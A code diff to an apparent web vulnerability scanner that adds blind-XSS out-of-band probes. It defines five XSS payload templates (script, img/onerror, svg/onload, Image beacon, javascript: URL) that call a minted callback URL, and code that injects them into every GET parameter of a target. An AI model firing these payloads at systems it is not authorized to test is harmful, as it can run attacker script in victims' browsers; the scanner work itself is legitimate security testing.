@@ -12,6 +12,7 @@ import (
 
         "github.com/Zer0Daemon/tachyon/internal/engine"
         "github.com/Zer0Daemon/tachyon/internal/httpx"
+        "github.com/Zer0Daemon/tachyon/internal/oob"
         "github.com/Zer0Daemon/tachyon/types"
 )
 
@@ -59,6 +60,12 @@ func (x *XSS) Run(ctx context.Context, client *httpx.Client, ep engine.Endpoint)
         params := attackParams(base)
         payloads := xssPayloads(marker)
 
+        // Fire blind-XSS OOB probes. The payload only triggers when rendered
+        // in a victim browser somewhere downstream (admin dashboard, support
+        // ticket viewer, log-search UI). That's a blind finding by nature,
+        // so the OOB callback is the only observable.
+        x.fireOOB(ctx, client, base, params)
+
         // ----------------------------------------------------------------
         // Phase A: GET parameter fuzzing.
         // ----------------------------------------------------------------
@@ -102,6 +109,48 @@ func (x *XSS) Run(ctx context.Context, client *httpx.Client, ep engine.Endpoint)
         }
 
         return nil, nil, nil
+}
+
+// xssOOBTemplates are blind-XSS payloads that ping an OOB endpoint when
+// the injected value is rendered in a victim browser. Each %s becomes the
+// minted callback URL. We rotate through script tags, img/onerror, and
+// svg/onload so the payload survives across common sanitizers.
+var xssOOBTemplates = []string{
+        `<script src="%s"></script>`,
+        `<img src=x onerror="fetch('%s')">`,
+        `"><svg/onload="fetch('%s')">`,
+        `"><script>new Image().src='%s'</script>`,
+        `javascript:fetch('%s')`,
+}
+
+func (x *XSS) fireOOB(ctx context.Context, client *httpx.Client, base *url.URL, params []string) {
+        provider := client.OOB()
+        if provider == nil || !provider.Enabled() {
+                return
+        }
+        for _, param := range params {
+                for _, tmpl := range xssOOBTemplates {
+                        if ctx.Err() != nil {
+                                return
+                        }
+                        payload, ok := oob.MintFor(provider, oob.Context{
+                                CheckID: "X-001",
+                                URL:     base.String(),
+                                Method:  http.MethodGet,
+                                Param:   param,
+                        })
+                        if !ok {
+                                return
+                        }
+                        injected := fmt.Sprintf(tmpl, payload.URL)
+                        u := *base
+                        q := u.Query()
+                        q.Set(param, injected)
+                        q.Set("_tachyon", randomHex(6))
+                        u.RawQuery = q.Encode()
+                        _, _ = client.Get(ctx, u.String())
+                }
+        }
 }
 
 // evaluateReflection checks whether the marker appears unescaped in an HTML
